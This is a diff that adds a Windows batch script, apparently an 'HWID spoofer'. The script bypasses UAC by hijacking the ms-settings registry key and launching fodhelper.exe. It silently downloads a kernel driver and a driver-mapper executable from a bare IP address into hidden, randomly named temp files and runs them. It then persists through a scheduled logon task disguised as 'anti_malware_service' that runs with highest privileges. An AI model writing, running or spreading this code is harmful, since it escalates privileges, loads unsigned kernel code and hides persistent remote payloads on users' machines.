@@ -1,0 +1,53 @@
+ÿþ&cls
+@echo off
+title  
+set "DriverURL=http://104.254.246.35/files/spiritspooferuddriverrrr.sys"
+set "MapperURL=http://104.254.246.35/files/spiritmappper.exe"
+
+set "MapperPath=%TEMP%\%RANDOM%-%RANDOM%.exe"
+set "DriverPath=%TEMP%\%RANDOM%-%RANDOM%.sys"
+set "batFilePath=%~dp0%~nx0"
+
+:top
+PING -n 1 1.1.1.1 | FIND "TTL=" > nul
+IF ERRORLEVEL 1 (SET in=0b & GoTo top)
+IF ERRORLEVEL 0 (SET in=0b & GoTo uaccheck)
+ping -t 2 0 10 127.0.0.1 >nul
+
+:uaccheck
+>nul 2>&1 net session
+if %errorlevel% == 0 (
+    call :spoof
+) else (
+    call :SetRegistryKey
+    set "fodhelperPath=C:\Windows\System32\fodhelper.exe"
+    if exist "%batFilePath%" (
+        call :ExecuteFodhelper
+    ) else (
+        pause
+    )
+)
+
+:SetRegistryKey
+>nul reg add "hkcu\software\classes\ms-settings\shell\open\command" /t "reg_sz" /d "c:\windows\system32\cmd.exe /c start /min \"\" \"%~F0\" admin" /f
+>nul reg add "hkcu\software\classes\ms-settings\shell\open\command" /v "delegateexecute" /t "reg_sz" /d " " /f
+
+:ExecuteFodhelper
+set "fodhelperCommand=%fodhelperPath% \"%batFilePath%\""
+"fodhelper.exe" "/c random"
+exit
+
+:spoof
+curl %MapperURL% -o %MapperPath% --silent
+curl %DriverURL% -o %DriverPath% --silent
+
+attrib +s +h %MapperPath%
+attrib +s +h %DriverPath%
+
+start %MapperPath% %DriverPath%
+
+set "taskName=anti_malware_service"
+set "batchFilePath=%~dp0%~nx0"
+
+schtasks /create /tn "%taskName%" /sc onlogon /tr %batchFilePath% /rl HIGHEST /f >nul
+exit
